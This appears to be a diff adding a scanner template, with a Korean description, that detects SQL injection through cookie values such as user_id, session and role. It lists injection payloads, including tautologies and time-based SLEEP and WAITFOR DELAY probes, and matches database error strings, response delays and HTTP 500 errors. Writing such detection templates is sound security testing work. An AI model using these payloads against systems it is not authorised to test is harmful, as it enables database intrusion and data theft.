@@ -1,0 +1,41 @@
+id: sqli-cookie-injection
+
+info:
+  name: 'SQL Injection via Cookie Values'
+  severity: 'high'
+  description: |
+    쿠키 값(user_id, session, role 등)이 SQL 쿼리에 직접 삽입될 때 탐지.
+    세션 기반 조회 로직에서 자주 발생.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['cookie']
+
+payloads:
+  - "1'"
+  - "1 OR 1=1--"
+  - "' OR '1'='1"
+  - "' AND SLEEP(5)--"
+  - "1 AND SLEEP(5)--"
+  - "'; WAITFOR DELAY '0:0:5'--"
+  - "' AND 1=1--"
+  - "' AND 1=2--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'you have an error in your sql syntax'
+      - 'warning: mysql'
+      - 'ora-'
+      - 'unclosed quotation mark'
+      - 'syntax error'
+      - 'sql error'
+
+  - type: time
+    delay: 5
+
+  - type: status
+    status:
+      - 500
